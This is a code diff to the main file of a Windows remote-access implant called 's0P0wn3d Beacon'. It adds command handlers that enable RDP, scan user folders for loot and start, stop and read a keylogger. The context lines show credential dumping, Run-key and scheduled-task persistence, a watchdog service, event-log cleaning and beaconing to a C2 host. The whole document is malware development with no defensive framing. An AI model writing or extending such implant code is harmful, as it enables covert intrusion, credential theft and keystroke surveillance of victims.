@@ -1,5 +1,5 @@
 /*
- * agent/main.c — s0P0wn3d Beacon (M4)
+ * agent/main.c — s0P0wn3d Beacon (M5)
  *
  * Windows agent with:
  *   - RSA-2048 key exchange
@@ -30,6 +30,9 @@
 #include "memdump.h"
 #include "persist.h"
 #include "stealth.h"
+#include "rdp.h"
+#include "loot.h"
+#include "keylog.h"
 
 #pragma comment(lib, "ws2_32.lib")
 #pragma comment(lib, "ole32.lib")
@@ -50,7 +53,7 @@ static agent_state_t g_state;
 static void generate_session_id(char *out, size_t out_size)
 {
     GUID guid;
-    CoCreateGuid(&guid, NULL);
+    CoCreateGuid(&guid);
     snprintf(out, out_size,
              "%08lX-%04X-%04X-%02X%02X-%02X%02X%02X%02X%02X%02X",
              (unsigned long)guid.Data1,
@@ -419,6 +422,39 @@ static void dispatch_command(const command_t *cmd,
     } else if (strcmp(cmd->cmd, CMD_CLEAN_LOGS) == 0) {
         handle_clean_logs(output, output_size);
 
+    } else if (strcmp(cmd->cmd, CMD_RDP_ON) == 0) {
+        if (rdp_enable() == 0)
+            snprintf(output, output_size, "rdp: enabled (port 3389 open)\n");
+        else
+            snprintf(output, output_size, "rdp: enable failed (need admin?)\n");
+
+    } else if (strcmp(cmd->cmd, CMD_RDP_OFF) == 0) {
+        if (rdp_disable() == 0)
+            snprintf(output, output_size, "rdp: disabled\n");
+        else
+            snprintf(output, output_size, "rdp: disable failed\n");
+
+    } else if (strcmp(cmd->cmd, CMD_LOOT) == 0) {
+        const char *path = (cmd->args && cmd->args[0]) ? cmd->args : "C:\\Users";
+        loot_scan(path, output, output_size, 5);
+
+    } else if (strcmp(cmd->cmd, CMD_KEYLOG_START) == 0) {
+        if (keylog_start() == 0)
+            snprintf(output, output_size, "keylog: started\n");
+        else
+            snprintf(output, output_size, "keylog: already running or failed\n");
+
+    } else if (strcmp(cmd->cmd, CMD_KEYLOG_STOP) == 0) {
+        if (keylog_stop() == 0)
+            snprintf(output, output_size, "keylog: stopped\n");
+        else
+            snprintf(output, output_size, "keylog: not running\n");
+
+    } else if (strcmp(cmd->cmd, CMD_KEYLOG_READ) == 0) {
+        int len = keylog_read(output, output_size);
+        if (len == 0)
+            snprintf(output, output_size, "keylog: (empty)\n");
+
     } else {
         snprintf(output, output_size, "unknown_cmd: %s\n", cmd->cmd);
     }
@@ -532,14 +568,13 @@ int main(void)
     generate_session_id(g_state.session_id, sizeof(g_state.session_id));
 
     printf("[agent] ═══════════════════════════════════════════\n");
-    printf("[agent]  s0P0wn3d Beacon — M4 (Stealth & Resilience)\n");
+    printf("[agent]  s0P0wn3d Beacon — M5 (Extended)\n");
     printf("[agent] ═══════════════════════════════════════════\n");
     printf("[agent] session: %s\n", g_state.session_id);
     printf("[agent] target:  %s:%d\n", C2_HOST, C2_PORT);
     printf("[agent] crypto:  RSA-2048-OAEP + AES-256-CBC\n");
-    printf("[agent] persist: Run key + Scheduled Task\n");
-    printf("[agent] watchdog: S0P0WN3DWatcher service\n");
-    printf("[agent] stealth:  Event log cleaning\n");
+    printf("[agent] modules: shell, creds, persist, stealth,\n");
+    printf("[agent]          rdp, loot, keylog\n");
     printf("[agent] ═══════════════════════════════════════════\n");
 
     beacon_loop();
